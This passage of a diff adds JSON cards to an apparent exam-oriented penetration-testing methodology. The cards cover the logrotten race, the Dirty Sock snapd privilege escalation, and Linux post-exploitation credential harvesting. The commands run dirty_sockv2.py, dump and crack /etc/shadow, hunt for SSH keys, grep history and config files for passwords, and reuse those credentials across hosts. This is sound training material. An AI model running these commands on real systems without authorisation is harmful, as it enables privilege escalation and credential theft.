+  "interpretation": "This is a narrow and timing-dependent technique, so decide against it quickly if the preconditions are not clean. You need four things at once: logrotate running as root, a stanza covering a file or directory you can write, the create directive rather than copytruncate, and a rotation that will occur within your window. Read the config for all four before compiling anything. Two config details decide it. copytruncate means the file is copied and truncated rather than recreated, which removes the window the exploit races for. An su directive in the stanza makes logrotate drop to another user, which removes the root privilege you were after. The timing problem is the practical killer: logrotate normally runs once a day from cron or a systemd timer, and you cannot trigger it as an unprivileged user, so if the next rotation is outside your exam window this is not a route no matter how exploitable it looks. Being a race, it can also simply lose and need retrying across rotations you may not get. Treat a clean read of the config that shows no writable covered path as a real negative and spend the time elsewhere - and if the config does look exploitable but the schedule does not cooperate, record it as a finding you could not use rather than grinding on it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The race was won and the payload ran as root - capture proof immediately"
+   },
+   {
+    "set": "done_none",
+    "when": "The config covers no log you can write, or uses copytruncate or su - COMPLETE, the technique does not apply here"
+   },
+   {
+    "set": "review",
+    "when": "Preconditions look right but the race has not been won yet - it is genuinely unreliable, so retry across rotations if the schedule allows"
+   },
+   {
+    "set": "blocked",
+    "when": "No compiler and no transferable binary, or the next rotation is outside your time - record it and pick another vector"
+   }
+  ],
+  "alternatives": [],
+  "conditional": {
+   "when": "logrotate runs as root on this target AND its configuration covers a log file or directory you can write to - check the config before anything else on this card"
+  },
+  "install": "logrotten is not packaged in Kali. Get logrotten.c from its Exploit-DB entry or GitHub, serve it from your Kali web server, and compile it on the target where possible so it matches that system's libc."
+ },
+ {
+  "id": "v3-lpe-12",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Snap package exploitation (dirty_sock)",
+  "description": "If snapd is running and the snap API socket is accessible, Dirty Sock (CVE-2019-7304) creates a local user with sudo access by installing a malicious snap package.",
+  "commands": [
+   {
+    "cmd": "snap version && systemctl status snapd",
+    "explanation": "Version and service state together. snapd below 2.37.1 is the vulnerable range, and the version is the whole decision"
+   },
+   {
+    "cmd": "ls -la /run/snapd.socket",
+    "explanation": "Whether the API socket is there and whether you can reach it. The bug is reached through this socket, so no access means no exploit"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "linux-exploit-suggester",
+    "url": "https://github.com/The-Z-Labs/linux-exploit-suggester"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether this target runs a snapd old enough for Dirty Sock, which creates a sudo-capable local account through the snap API socket.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "snapd running with a version below 2.37.1, and the API socket accessible from your account",
+    "need": "shell"
+   },
+   {
+    "text": "python3 on the target and the exploit script transferred to it"
+   }
+  ],
+  "expected": "snap version prints a block of version lines - snap, snapd, series and the distribution. systemctl status prints the unit state, active (running) when it is up. The socket listing shows something like srw-rw-rw- 1 root root 0 /run/snapd.socket. On success the exploit reports that it created the user, and su then gives you a shell as dirty_sock from which sudo su returns root.",
+  "interpretation": "This one is almost entirely a version question, which makes it quick to rule in or out: snapd before 2.37.1 is vulnerable, anything at or above that is not, and the version line from snap version answers it in a second. If snapd is not installed at all, which is the normal case outside the Ubuntu family, close the card. Where it gets confusing is the socket: /run/snapd.socket is frequently world-writable by design, so seeing permissive modes there is not itself the finding - the version is. Note what the exploit actually gives you: a new local account with sudo rights, so you reach root in two steps rather than getting a root shell directly, and the first of those steps is su, which needs a PTY. A dumb reverse shell will report an authentication failure here even when everything worked, so upgrade the shell before concluding the exploit failed. Be aware that this creates a real user account on the box, which is a loud, persistent change - take your proof promptly and write down what you created. And weigh it like any public exploit: it is a known-CVE route, so if snapd is modern, the intended path is somewhere in the configuration and this card is a clean negative.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "snapd below 2.37.1, the exploit ran, and the created account's sudo rights give you root - confirm with id and capture proof"
+   },
+   {
+    "set": "done_none",
+    "when": "snapd is absent, or its version is 2.37.1 or newer - COMPLETE, this exploit does not apply"
+   },
+   {
+    "set": "review",
+    "when": "The version looks vulnerable but the exploit reports no success, or su fails - check for a PTY and confirm the socket is reachable before writing it off"
+   },
+   {
+    "set": "blocked",
+    "when": "No python3 on the target, or the script cannot be transferred - note the vulnerable version as an unexploited finding"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 dirty_sockv2.py",
+    "explanation": "Run the exploit. On success it registers a local account named dirty_sock with the password dirty_sock and sudo rights",
+    "note": "The script has to be transferred to the target and needs python3 there. It creates a real local user, which is a conspicuous and persistent change - note it so you can report it accurately."
+   },
+   {
+    "cmd": "su dirty_sock",
+    "explanation": "Switch to that account, then use its sudo rights to become root",
+    "note": "su needs a PTY. On a dumb reverse shell it will fail with an authentication error even with the right password, so upgrade the shell first."
+   }
+  ],
+  "conditional": {
+   "when": "snapd is installed and running on the target - this is an Ubuntu-family thing, and on a box without snapd there is nothing here"
+  },
+  "install": "dirty_sockv2.py is not packaged. Fetch it from its Exploit-DB entry (CVE-2019-7304) or the original research repository onto Kali, serve it, and transfer it to the target, which needs python3 to run it."
+ },
+ {
+  "id": "v3-sa-postlinux",
+  "phase": "Standalone: Linux Post-Exploitation",
+  "title": "Linux post-exploit — harvest creds & pivot",
+  "description": "After getting root on a Linux box: grab shadow hashes, SSH keys, config files with passwords, database creds. Test everything against other machines.",
+  "commands": [
+   {
+    "cmd": "cat /etc/shadow",
+    "explanation": "Shadow hashes. Only the entries with a real $-prefixed hash are worth anything"
+   },
+   {
+    "cmd": "unshadow /etc/passwd /etc/shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Combine passwd and shadow and crack. The hash prefix decides the format - the note below has the mapping"
+   },
+   {
+    "cmd": "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
+    "explanation": "SSH private keys, the best find on this card: try each one against every other host and username you know"
+   },
+   {
+    "cmd": "cat /home/*/.bash_history 2>/dev/null | grep -i 'pass\\|ssh\\|mysql\\|sudo'",
+    "explanation": "History files, which leak passwords typed on the command line more often than any config file does"
+   }
+  ],
+  "links": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "PayloadsAllTheThings — Linux PrivEsc",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Linux%20-%20Privilege%20Escalation.md"
+   }
+  ],
+  "tools": [
+   "john",
+   "hashcat",
+   "ssh"
+  ],
+  "guides": [
+   {
+    "title": "Shadow hash cracking",
+    "text": "$6$ = SHA-512 (most common): hashcat -m 1800 or john --format=sha512crypt. $5$ = SHA-256: hashcat -m 7400. $1$ = MD5: hashcat -m 500. $y$ = yescrypt (newer distros): john only, no hashcat mode yet."
+   },
+   {
+    "title": "SSH key reuse",
+    "text": "Found an SSH key? Try it against every machine: ssh -i id_rsa user@$IP. Try all usernames from /etc/passwd. Check authorized_keys to see which users accept key auth."
+   },
+   {
+    "title": "Is this box in AD?",
+    "text": "Check: /etc/krb5.conf exists, realm/KDC settings point to a Windows DC. Check: /etc/sssd/sssd.conf or /etc/samba/smb.conf for domain join. If yes — creds found here may work for domain auth."
+   }
+  ],
+  "kind": "check",
+  "objective": "Harvest everything on a rooted Linux host that could authenticate you somewhere else, and establish whether the host talks to a domain.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "Root on the host - /etc/shadow and most of these paths read nothing without it",
+    "need": "root"
+   },
+   {
+    "text": "A stabilised shell, because several of these commands produce long output",
+    "need": "shell"
+   }
+  ],
+  "expected": "/etc/shadow lines look like user:$6$salt$hash:19000:0:99999:7:::. Accounts whose hash field is * or ! have no usable password and nothing to crack. john prints each password as it cracks it and ends with a session-completed line. The find and grep commands print paths one per line, or nothing at all.",
+  "interpretation": "Most shadow entries are service accounts whose password field is * or !, which is not a hash - feeding those to john wastes a run, so filter to the $-prefixed lines first. The prefix also decides the format, and getting it wrong is the usual reason john reports no hashes loaded. Cracking a Linux password matters mainly for reuse: the same string on a web application, a database or a Windows account is the actual prize, so spray what you crack rather than admiring it. SSH keys are better than passwords here - try each against every host and every username you have seen, and note that an encrypted key needs converting before it can be cracked at all. One concrete gap: the history command covers /home/* only, so root's own history file is not included, and that is frequently the richest file on the box - read it separately. Check whether the host is domain-joined before you decide this is a standalone: a Kerberos configuration or a cached ticket means anything you find here may be a domain credential and the AD workflow applies. Finally, capture the privileged proof with id or whoami and the host's addresses in the same screenshot before you start pillaging, and record which host each credential came from - unattributed loot is nearly useless later.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hashes cracked, an SSH key, or a password in a config or history file - test every one of them against every other host"
+   },
+   {
+    "set": "done_none",
+    "when": "Every path checked: shadow entries locked or uncrackable, no keys, nothing in configs or history - a real result; this host's value is its position"
+   },
+   {
+    "set": "review",
+    "when": "Hashes recovered but not cracked, or the slow greps unfinished - leave them running and come back rather than calling this complete"
+   },
+   {
+    "set": "blocked",
+    "when": "Not root - /etc/shadow and most of these paths return nothing. Finish privilege escalation first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "cat /home/*/.ssh/authorized_keys 2>/dev/null",
+    "explanation": "Who is allowed in by key here. Those usernames usually exist on the other boxes too"
+   },
+   {
+    "cmd": "find / -name '*.conf' -o -name '*.cfg' -o -name '*.ini' -o -name '.env' 2>/dev/null | head -30",
+    "explanation": "Configuration files, where database passwords and API keys sit in clear",
+    "note": "head -30 truncates hard; widen it or target specific directories once you know the layout."
+   },
+   {
+    "cmd": "grep -ri 'password\\|passwd\\|pass=' /var/www/ /opt/ /etc/ 2>/dev/null | grep -v 'Binary'",
+    "explanation": "Grep for password strings across the web root, /opt and /etc",
+    "note": "Slow and very noisy. Run it in a second shell and skim rather than read."
+   },
+   {
+    "cmd": "cat /etc/krb5.conf 2>/dev/null && klist 2>/dev/null",
+    "explanation": "Kerberos configuration and any cached ticket - if these exist, this host is joined to a domain"
+   },
+   {
+    "cmd": "ss -tlnp",
+    "explanation": "Listening services, including databases bound to localhost that your port scan could never see"
+   },
+   {
+    "cmd": "ip route && cat /etc/resolv.conf",
+    "explanation": "Routes and DNS: other subnets the host can reach, and the domain it resolves against"
+   }
+  ]
+ }
+]
